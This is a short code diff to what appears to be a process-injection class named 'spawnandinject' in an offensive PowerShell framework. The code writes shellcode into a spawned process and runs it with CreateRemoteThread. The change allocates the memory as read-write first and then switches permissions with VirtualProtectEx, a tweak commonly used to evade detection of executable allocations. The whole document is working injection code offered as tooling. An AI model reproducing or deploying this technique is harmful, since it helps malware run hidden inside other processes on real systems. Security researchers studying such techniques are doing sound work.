@@ -35,8 +35,11 @@ class spawnandinject:
     # Obtain the required handles from the PROCESS_INFORMATION structure
     $hProcess = $processInformation.hProcess
 
-    $address = {VirtualAllocEx}($hProcess, [IntPtr]::Zero, $shellcode.Length, 0x3000, $memoryPermission)
+    $address = {VirtualAllocEx}($hProcess, [IntPtr]::Zero, $shellcode.Length, 0x3000, 0x4)
     {WriteProcessMemory}($hProcess, $address, $shellcode, $shellcode.Length, [IntPtr]::Zero)
+    $oldProtect = [uint32]0
+    $result = {VirtualProtectEx}($hProcess, $address, $shellcode.Length, $memoryPermission, [ref]$oldProtect)
+
     $thread = {CreateRemoteThread}($hProcess, 0, [IntPtr]::Zero, $address, [IntPtr]::Zero, 0, [IntPtr]::Zero)
     {WaitForSingleObject}($thread, 500)
     {CloseHandle}($thread)
